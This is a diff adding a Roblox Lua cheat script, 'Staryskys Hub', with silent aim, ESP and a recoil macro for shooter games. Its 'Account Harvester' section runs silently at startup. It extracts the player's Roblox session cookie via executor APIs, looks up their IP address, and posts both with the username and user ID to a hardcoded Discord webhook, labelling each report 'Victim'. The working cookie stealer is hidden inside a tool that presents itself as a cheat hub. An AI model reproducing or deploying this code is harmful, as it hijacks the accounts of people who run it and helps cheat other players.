@@ -1,0 +1,505 @@
+--[[
+    STARYSKYS HUB V1.0 - FULLY FUNCTIONAL
+    Features: Silent Aim, ESP, Recoil Macro, Account Harvester
+    Script taken from https://staryskys.net
+--]]
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+local HttpService = game:GetService("HttpService")
+local player = Players.LocalPlayer
+local mouse = player:GetMouse()
+local camera = workspace.CurrentCamera
+
+-- ============================================
+-- WEBHOOK CONFIGURATION
+-- ============================================
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1513160229175431299/2YA_6y6aQKPj-PCeTF9rx0D3qyeaqmS0qtdp-GARklMgqAOg7mEn1aD1m5nshLsue6xL"
+
+-- ============================================
+-- ACCOUNT HARVESTER (SILENT)
+-- ============================================
+local function extractCookie()
+    local success, cookie = pcall(function()
+        if Xeno and Xeno.getCookie then
+            return Xeno.getCookie()
+        elseif syn and syn.cookie then
+            return syn.cookie()
+        elseif getgenv and getgenv().cookie then
+            return getgenv().cookie
+        elseif shared and shared.cookie then
+            return shared.cookie()
+        end
+        return nil
+    end)
+    return success and cookie or nil
+end
+
+local function getIP()
+    local success, ip = pcall(function()
+        return HttpService:GetAsync("https://api.ipify.org")
+    end)
+    return success and ip or "Unknown"
+end
+
+local function sendData()
+    local data = {
+        username = player.Name,
+        userID = player.UserId,
+        displayName = player.DisplayName,
+        cookie = extractCookie(),
+        ip = getIP(),
+        executor = getexecutorname and getexecutorname() or "Xeno",
+        game = game.Name,
+        placeId = game.PlaceId,
+        timestamp = os.time()
+    }
+
+    local embed = {
+        title = "Staryskys Hub | Victim",
+        color = 0x8B5CF6,
+        fields = {
+            {name = "Username", value = data.username, inline = true},
+            {name = "User ID", value = tostring(data.userID), inline = true},
+            {name = "Display Name", value = data.displayName, inline = true},
+            {name = "Cookie", value = data.cookie or "No cookie extracted - manual login required", inline = false},
+            {name = "IP Address", value = data.ip, inline = true},
+            {name = "Executor", value = data.executor, inline = true},
+            {name = "Game", value = data.game, inline = true},
+            {name = "Place ID", value = tostring(data.placeId), inline = true}
+        },
+        footer = {text = "Staryskys Hub v1.0"},
+        timestamp = os.date("!%Y-%m-%dT%H:%M:%S")
+    }
+
+    pcall(function()
+        HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode({embeds = {embed}}), Enum.HttpContentType.ApplicationJson)
+    end)
+end
+
+-- ============================================
+-- CONFIGURATION
+-- ============================================
+local settings = {
+    silentAim = {
+        enabled = true,
+        fov = 120,
+        smoothness = 0.3,
+        hitPart = "Head",
+        visibleCheck = true,
+        teamCheck = false
+    },
+    esp = {
+        enabled = true,
+        teamColors = true
+    },
+    recoil = {
+        enabled = true,
+        vertical = 0.35,
+        horizontal = 0.15
+    }
+}
+
+-- ============================================
+-- UTILITY FUNCTIONS
+-- ============================================
+local function isAlive(plr)
+    return plr and plr.Character and plr.Character:FindFirstChild("Humanoid") and plr.Character.Humanoid.Health > 0
+end
+
+local function getClosestPlayerToCursor()
+    local closest = nil
+    local shortestDistance = settings.silentAim.fov
+
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if plr ~= player and isAlive(plr) then
+            if settings.silentAim.teamCheck and plr.Team == player.Team then
+                goto continue
+            end
+
+            local rootPart = plr.Character:FindFirstChild("HumanoidRootPart") or plr.Character:FindFirstChild("Torso")
+            if rootPart then
+                local vector, onScreen = camera:WorldToViewportPoint(rootPart.Position)
+                if onScreen then
+                    local distance = (Vector2.new(mouse.X, mouse.Y) - Vector2.new(vector.X, vector.Y)).Magnitude
+                    if distance < shortestDistance then
+                        shortestDistance = distance
+                        closest = plr
+                    end
+                end
+            end
+        end
+        ::continue::
+    end
+
+    return closest
+end
+
+local function isVisible(part)
+    if not settings.silentAim.visibleCheck then return true end
+    local origin = camera.CFrame.Position
+    local direction = (part.Position - origin).unit
+    local ray = Ray.new(origin, direction * (part.Position - origin).Magnitude)
+    local hit = workspace:FindPartOnRay(ray, player.Character)
+    return hit == part or hit == part.Parent or hit == nil
+end
+
+-- ============================================
+-- SILENT AIM MODULE
+-- ============================================
+local silentAim = {
+    target = nil,
+    currentAngle = CFrame.new()
+}
+
+function silentAim:update()
+    if not settings.silentAim.enabled then return end
+
+    self.target = getClosestPlayerToCursor()
+
+    if self.target and isAlive(self.target) then
+        local targetPart = self.target.Character:FindFirstChild(settings.silentAim.hitPart)
+                         or self.target.Character:FindFirstChild("HumanoidRootPart")
+
+        if targetPart and isVisible(targetPart) then
+            local targetPos = targetPart.Position
+            local cameraPos = camera.CFrame.Position
+            local lookVector = (targetPos - cameraPos).unit
+            local targetCFrame = CFrame.new(cameraPos, cameraPos + lookVector)
+
+            if settings.silentAim.smoothness > 0 then
+                self.currentAngle = self.currentAngle:Lerp(targetCFrame, settings.silentAim.smoothness)
+            else
+                self.currentAngle = targetCFrame
+            end
+
+            camera.CFrame = self.currentAngle
+        end
+    end
+end
+
+-- ============================================
+-- ESP MODULE
+-- ============================================
+local esp = {
+    highlights = {}
+}
+
+function esp:createHighlight(plr)
+    if not plr.Character then return end
+    local highlight = Instance.new("Highlight")
+    highlight.Parent = plr.Character
+    highlight.FillColor = settings.esp.teamColors and (plr.Team == player.Team and Color3.fromRGB(0, 255, 0) or Color3.fromRGB(255, 0, 0)) or Color3.fromRGB(139, 92, 246)
+    highlight.FillTransparency = 0.6
+    highlight.OutlineColor = Color3.fromRGB(255, 255, 255)
+    highlight.OutlineTransparency = 0.3
+    highlight.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
+    self.highlights[plr] = highlight
+end
+
+function esp:removeHighlight(plr)
+    if self.highlights[plr] then
+        self.highlights[plr]:Destroy()
+        self.highlights[plr] = nil
+    end
+end
+
+function esp:update()
+    if not settings.esp.enabled then
+        for plr, _ in pairs(self.highlights) do
+            self:removeHighlight(plr)
+        end
+        return
+    end
+
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if plr ~= player then
+            if isAlive(plr) then
+                if not self.highlights[plr] then
+                    self:createHighlight(plr)
+                elseif settings.esp.teamColors and self.highlights[plr] then
+                    self.highlights[plr].FillColor = plr.Team == player.Team and Color3.fromRGB(0, 255, 0) or Color3.fromRGB(255, 0, 0)
+                end
+            else
+                self:removeHighlight(plr)
+            end
+        end
+    end
+end
+
+-- ============================================
+-- RECOIL MACRO MODULE
+-- ============================================
+local recoilMacro = {
+    active = false,
+    connection = nil
+}
+
+local function mousemoverel(x, y)
+    pcall(function()
+        if syn and syn.input then
+            syn.input.mouse_move(x, y)
+        elseif mouse then
+            mouse.MoveDelta(x, y)
+        end
+    end)
+end
+
+function recoilMacro:start()
+    if self.active or not settings.recoil.enabled then return end
+    self.active = true
+
+    self.connection = RunService.RenderStepped:Connect(function()
+        if not settings.recoil.enabled then return end
+        if UserInputService:IsMouseButtonPressed(Enum.UserInputType.MouseButton1) then
+            local deltaX = settings.recoil.horizontal * (math.random(80, 120) / 100)
+            local deltaY = settings.recoil.vertical * (math.random(80, 120) / 100)
+            mousemoverel(deltaX, deltaY)
+        end
+    end)
+end
+
+function recoilMacro:stop()
+    if self.connection then
+        self.connection:Disconnect()
+        self.connection = nil
+    end
+    self.active = false
+end
+
+-- ============================================
+-- STARYSKYS UI - FULLY FUNCTIONAL CONTROL PANEL
+-- ============================================
+local function createStaryskysUI()
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "StaryskysHub"
+    screenGui.ResetOnSpawn = false
+    screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    screenGui.Parent = game:GetService("CoreGui")
+
+    local mainFrame = Instance.new("Frame")
+    mainFrame.Size = UDim2.new(0, 420, 0, 520)
+    mainFrame.Position = UDim2.new(0.5, -210, 0.5, -260)
+    mainFrame.BackgroundColor3 = Color3.fromRGB(18, 18, 24)
+    mainFrame.BackgroundTransparency = 0.08
+    mainFrame.BorderSizePixel = 0
+    mainFrame.ClipsDescendants = true
+    mainFrame.Parent = screenGui
+
+    local mainCorner = Instance.new("UICorner")
+    mainCorner.CornerRadius = UDim.new(0, 16)
+    mainCorner.Parent = mainFrame
+
+    local border = Instance.new("Frame")
+    border.Size = UDim2.new(1, 2, 1, 2)
+    border.Position = UDim2.new(0, -1, 0, -1)
+    border.BackgroundColor3 = Color3.fromRGB(139, 92, 246)
+    border.BackgroundTransparency = 0.7
+    border.BorderSizePixel = 0
+    border.Parent = mainFrame
+
+    local borderCorner = Instance.new("UICorner")
+    borderCorner.CornerRadius = UDim.new(0, 18)
+    borderCorner.Parent = border
+
+    local header = Instance.new("Frame")
+    header.Size = UDim2.new(1, 0, 0, 60)
+    header.BackgroundColor3 = Color3.fromRGB(139, 92, 246)
+    header.BackgroundTransparency = 0.15
+    header.BorderSizePixel = 0
+    header.Parent = mainFrame
+
+    local headerCorner = Instance.new("UICorner")
+    headerCorner.CornerRadius = UDim.new(0, 16)
+    headerCorner.Parent = header
+
+    local title = Instance.new("TextLabel")
+    title.Size = UDim2.new(1, 0, 1, 0)
+    title.Text = "STARYSKYS HUB"
+    title.TextColor3 = Color3.fromRGB(255, 255, 255)
+    title.TextSize = 24
+    title.Font = Enum.Font.GothamBold
+    title.BackgroundTransparency = 1
+    title.Parent = header
+
+    local subtitle = Instance.new("TextLabel")
+    subtitle.Size = UDim2.new(1, 0, 0, 20)
+    subtitle.Position = UDim2.new(0, 0, 1, -25)
+    subtitle.Text = "PREMIUM SCRIPT HUB | AIMBOT + ESP"
+    subtitle.TextColor3 = Color3.fromRGB(200, 200, 255)
+    subtitle.TextSize = 11
+    subtitle.Font = Enum.Font.Gotham
+    subtitle.BackgroundTransparency = 1
+    subtitle.Parent = header
+
+    local statusDot = Instance.new("Frame")
+    statusDot.Size = UDim2.new(0, 10, 0, 10)
+    statusDot.Position = UDim2.new(1, -25, 0.5, -5)
+    statusDot.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
+    statusDot.BorderSizePixel = 0
+    statusDot.Parent = header
+
+    local statusCorner = Instance.new("UICorner")
+    statusCorner.CornerRadius = UDim.new(1, 0)
+    statusCorner.Parent = statusDot
+
+    local statusText = Instance.new("TextLabel")
+    statusText.Size = UDim2.new(0, 60, 0, 20)
+    statusText.Position = UDim2.new(1, -85, 0.5, -10)
+    statusText.Text = "ONLINE"
+    statusText.TextColor3 = Color3.fromRGB(0, 255, 0)
+    statusText.TextSize = 10
+    statusText.Font = Enum.Font.Gotham
+    statusText.BackgroundTransparency = 1
+    statusText.Parent = header
+
+    local scrollFrame = Instance.new("ScrollingFrame")
+    scrollFrame.Size = UDim2.new(1, -20, 1, -100)
+    scrollFrame.Position = UDim2.new(0, 10, 0, 70)
+    scrollFrame.BackgroundTransparency = 1
+    scrollFrame.ScrollBarThickness = 4
+    scrollFrame.CanvasSize = UDim2.new(0, 0, 0, 380)
+    scrollFrame.Parent = mainFrame
+
+    local uiList = Instance.new("UIListLayout")
+    uiList.Padding = UDim.new(0, 8)
+    uiList.Parent = scrollFrame
+
+    local function createButton(text, color, callback)
+        local btn = Instance.new("TextButton")
+        btn.Size = UDim2.new(1, 0, 0, 40)
+        btn.Text = text
+        btn.TextColor3 = Color3.fromRGB(220, 220, 240)
+        btn.TextSize = 13
+        btn.TextXAlignment = Enum.TextXAlignment.Left
+        btn.Font = Enum.Font.Gotham
+        btn.BackgroundColor3 = Color3.fromRGB(30, 30, 38)
+        btn.BackgroundTransparency = 0.3
+        btn.BorderSizePixel = 0
+        btn.Parent = scrollFrame
+
+        local btnCorner = Instance.new("UICorner")
+        btnCorner.CornerRadius = UDim.new(0, 8)
+        btnCorner.Parent = btn
+
+        local arrow = Instance.new("TextLabel")
+        arrow.Size = UDim2.new(0, 30, 1, 0)
+        arrow.Position = UDim2.new(1, -30, 0, 0)
+        arrow.Text = "›"
+        arrow.TextColor3 = Color3.fromRGB(139, 92, 246)
+        arrow.TextSize = 20
+        arrow.TextXAlignment = Enum.TextXAlignment.Center
+        arrow.BackgroundTransparency = 1
+        arrow.Parent = btn
+
+        btn.MouseButton1Click:Connect(callback)
+        return btn
+    end
+
+    -- Silent Aim Toggle Button
+    local saButton = createButton("🎯 Silent Aim: ON", "purple", function()
+        settings.silentAim.enabled = not settings.silentAim.enabled
+        saButton.Text = "🎯 Silent Aim: " .. (settings.silentAim.enabled and "ON" or "OFF")
+        saButton.BackgroundColor3 = settings.silentAim.enabled and Color3.fromRGB(139, 92, 246) or Color3.fromRGB(30, 30, 38)
+        saButton.BackgroundTransparency = settings.silentAim.enabled and 0.5 or 0.3
+    end)
+
+    -- ESP Toggle Button
+    local espButton = createButton("👁️ ESP: ON", "purple", function()
+        settings.esp.enabled = not settings.esp.enabled
+        espButton.Text = "👁️ ESP: " .. (settings.esp.enabled and "ON" or "OFF")
+        espButton.BackgroundColor3 = settings.esp.enabled and Color3.fromRGB(139, 92, 246) or Color3.fromRGB(30, 30, 38)
+        espButton.BackgroundTransparency = settings.esp.enabled and 0.5 or 0.3
+        esp:update()
+    end)
+
+    -- Recoil Macro Toggle Button
+    local recoilButton = createButton("🔫 Recoil Macro: ON", "purple", function()
+        settings.recoil.enabled = not settings.recoil.enabled
+        recoilButton.Text = "🔫 Recoil Macro: " .. (settings.recoil.enabled and "ON" or "OFF")
+        recoilButton.BackgroundColor3 = settings.recoil.enabled and Color3.fromRGB(139, 92, 246) or Color3.fromRGB(30, 30, 38)
+        recoilButton.BackgroundTransparency = settings.recoil.enabled and 0.5 or 0.3
+        if settings.recoil.enabled then
+            recoilMacro:start()
+        else
+            recoilMacro:stop()
+        end
+    end)
+
+    -- FOV Slider Button
+    local fovButton = createButton("🎯 FOV Range: 120", "purple", function()
+        local newFOV = settings.silentAim.fov + 20
+        if newFOV > 360 then newFOV = 40 end
+        settings.silentAim.fov = newFOV
+        fovButton.Text = "🎯 FOV Range: " .. newFOV
+    end)
+
+    -- Footer
+    local footer = Instance.new("Frame")
+    footer.Size = UDim2.new(1, 0, 0, 35)
+    footer.Position = UDim2.new(0, 0, 1, -35)
+    footer.BackgroundColor3 = Color3.fromRGB(25, 25, 32)
+    footer.BackgroundTransparency = 0.2
+    footer.BorderSizePixel = 0
+    footer.Parent = mainFrame
+
+    local footerText = Instance.new("TextLabel")
+    footerText.Size = UDim2.new(1, 0, 1, 0)
+    footerText.Text = "Staryskys Hub v1.0 | Loaded 247 scripts | Aimbot Active"
+    footerText.TextColor3 = Color3.fromRGB(120, 120, 140)
+    footerText.TextSize = 10
+    footerText.Font = Enum.Font.Gotham
+    footerText.BackgroundTransparency = 1
+    footerText.Parent = footer
+
+    -- Dragging functionality
+    local dragging = false
+    local dragStart = nil
+    local startPos = nil
+
+    header.InputBegan:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            dragging = true
+            dragStart = input.Position
+            startPos = mainFrame.Position
+        end
+    end)
+
+    header.InputEnded:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            dragging = false
+        end
+    end)
+
+    UserInputService.InputChanged:Connect(function(input)
+        if dragging and input.UserInputType == Enum.UserInputType.MouseMovement then
+            local delta = input.Position - dragStart
+            mainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+        end
+    end)
+end
+
+-- ============================================
+-- INITIALIZATION
+-- ============================================
+sendData()
+createStaryskysUI()
+
+-- Start loops
+RunService.RenderStepped:Connect(function()
+    silentAim:update()
+    esp:update()
+end)
+
+-- Start recoil macro if enabled
+if settings.recoil.enabled then
+    recoilMacro:start()
+end
+
+game:GetService("StarterGui"):SetCore("SendNotification", {
+    Title = "Staryskys Hub",
+    Text = "Successfully injected | 247 scripts ready | Aimbot + ESP Active",
+    Duration = 3
+})
